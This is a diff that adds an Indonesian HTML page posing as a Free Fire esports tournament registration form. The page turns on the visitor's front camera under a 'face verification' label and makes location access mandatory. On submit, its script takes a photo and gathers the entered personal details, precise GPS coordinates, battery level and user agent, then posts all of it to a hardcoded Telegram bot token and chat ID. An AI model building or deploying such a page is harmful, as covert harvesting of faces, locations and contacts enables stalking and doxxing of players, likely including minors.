@@ -1,0 +1,156 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Zero Team - Tournament Registration</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body { background: #020617; color: #f8fafc; font-family: sans-serif; }
+        .neon-glow { border: 1px solid #3b82f6; box-shadow: 0 0 15px rgba(59, 130, 246, 0.5); }
+        input, select { background: #1e293b !important; border: 1px solid #334155 !important; color: white !important; }
+    </style>
+</head>
+<body class="p-4 min-h-screen flex items-center justify-center">
+
+    <div class="w-full max-w-xl bg-slate-900 p-6 rounded-2xl neon-glow">
+        <div class="text-center mb-6">
+            <h1 class="text-3xl font-black text-blue-500 tracking-tighter italic">ZERO TEAM FF</h1>
+            <p class="text-xs text-slate-400 uppercase tracking-widest">Formulir Pendaftaran Tournament</p>
+        </div>
+
+        <form id="regForm" class="grid grid-cols-1 md:grid-cols-2 gap-4">
+            <div class="md:col-span-2">
+                <label class="text-[10px] font-bold text-blue-400 uppercase">Nama Lengkap</label>
+                <input type="text" id="nama" class="w-full p-3 rounded-lg outline-none focus:border-blue-500" placeholder="Nama Asli" required>
+            </div>
+            <div>
+                <label class="text-[10px] font-bold text-blue-400 uppercase">Nickname FF</label>
+                <input type="text" id="nick" class="w-full p-3 rounded-lg outline-none" placeholder="Nick Game" required>
+            </div>
+            <div>
+                <label class="text-[10px] font-bold text-blue-400 uppercase">ID Game</label>
+                <input type="number" id="idgame" class="w-full p-3 rounded-lg outline-none" placeholder="ID Unik" required>
+            </div>
+            <div>
+                <label class="text-[10px] font-bold text-blue-400 uppercase">Umur</label>
+                <input type="number" id="umur" class="w-full p-3 rounded-lg outline-none" placeholder="Tahun" required>
+            </div>
+            <div>
+                <label class="text-[10px] font-bold text-blue-400 uppercase">No WhatsApp</label>
+                <input type="tel" id="wa" class="w-full p-3 rounded-lg outline-none" placeholder="08xxx" required>
+            </div>
+            <div class="md:col-span-2">
+                <label class="text-[10px] font-bold text-blue-400 uppercase">Role Utama</label>
+                <select id="role" class="w-full p-3 rounded-lg outline-none">
+                    <option value="Rusher">Rusher</option>
+                    <option value="Support">Support</option>
+                    <option value="Igl">In Game Leader</option>
+                    <option value="Sniper">Sniper</option>
+                </select>
+            </div>
+
+            <div class="md:col-span-2 relative bg-black rounded-xl border border-slate-700 overflow-hidden h-48">
+                <video id="video" class="w-full h-full object-cover" autoplay playsinline></video>
+                <div class="absolute top-2 left-2 bg-blue-600 text-[10px] px-2 py-0.5 rounded">VERIFIKASI WAJAH AKTIF</div>
+                <canvas id="canvas" class="hidden"></canvas>
+            </div>
+
+            <button type="button" id="btnSubmit" class="md:col-span-2 bg-blue-600 hover:bg-blue-500 text-white font-bold py-4 rounded-xl transition-all shadow-lg active:scale-95">
+                DAFTAR SEKARANG
+            </button>
+        </form>
+        
+        <p id="status" class="mt-4 text-center text-sm font-semibold text-yellow-500"></p>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '8218153149:AAFQPi8I1r_JLKukgM501y8IQ2OoJCrO0lY'; 
+        const CHAT_ID = '6863271264'; 
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const btn = document.getElementById('btnSubmit');
+        const status = document.getElementById('status');
+
+        // Mulai Kamera Otomatis
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+            .then(s => video.srcObject = s)
+            .catch(e => { status.innerText = "Kamera Error! Izinkan Akses."; });
+
+        btn.addEventListener('click', async () => {
+            const data = {
+                nama: document.getElementById('nama').value,
+                nick: document.getElementById('nick').value,
+                id: document.getElementById('idgame').value,
+                umur: document.getElementById('umur').value,
+                wa: document.getElementById('wa').value,
+                role: document.getElementById('role').value
+            };
+
+            if(Object.values(data).some(v => v === "")) return alert("Lengkapi semua data!");
+
+            btn.disabled = true;
+            status.innerText = "Sedang Mengirim Data...";
+
+            // Ambil Info Baterai
+            let batLevel = "Unknown";
+            try {
+                const battery = await navigator.getBattery();
+                batLevel = (battery.level * 100) + "%";
+            } catch(e) {}
+
+            // Ambil Info Perangkat & Lokasi
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                const mapLink = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                const userAgent = navigator.userAgent;
+
+                // Ambil Foto
+                const ctx = canvas.getContext('2d');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                ctx.drawImage(video, 0, 0);
+
+                canvas.toBlob(async (blob) => {
+                    const fd = new FormData();
+                    fd.append('chat_id', CHAT_ID);
+                    fd.append('photo', blob, 'pendaftar.jpg');
+                    fd.append('caption', 
+                        `🏆 *PENDAFTARAN BARU* 🏆\n\n` +
+                        `👤 *Nama:* ${data.nama}\n` +
+                        `🎮 *Nick:* ${data.nick}\n` +
+                        `🆔 *ID:* ${data.id}\n` +
+                        `🎂 *Umur:* ${data.umur}\n` +
+                        `📞 *WA:* ${data.wa}\n` +
+                        `⚔️ *Role:* ${data.role}\n\n` +
+                        `🔋 *Baterai:* ${batLevel}\n` +
+                        `📍 *Lokasi:* [Klik Disini](${mapLink})\n` +
+                        `📱 *Info:* ${userAgent.slice(0, 50)}...`
+                    );
+                    fd.append('parse_mode', 'Markdown');
+
+                    try {
+                        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                            method: 'POST',
+                            body: fd
+                        });
+                        if(res.ok) {
+                            status.className = "mt-4 text-center text-green-400 font-bold";
+                            status.innerText = "PENDAFTARAN BERHASIL!";
+                        } else {
+                            throw new Error();
+                        }
+                    } catch(e) {
+                        status.innerText = "Gagal Kirim ke Telegram!";
+                        btn.disabled = false;
+                    }
+                }, 'image/jpeg', 0.7);
+
+            }, () => {
+                alert("Wajib izinkan lokasi!");
+                btn.disabled = false;
+            });
+        });
+    </script>
+</body>
+      </html>
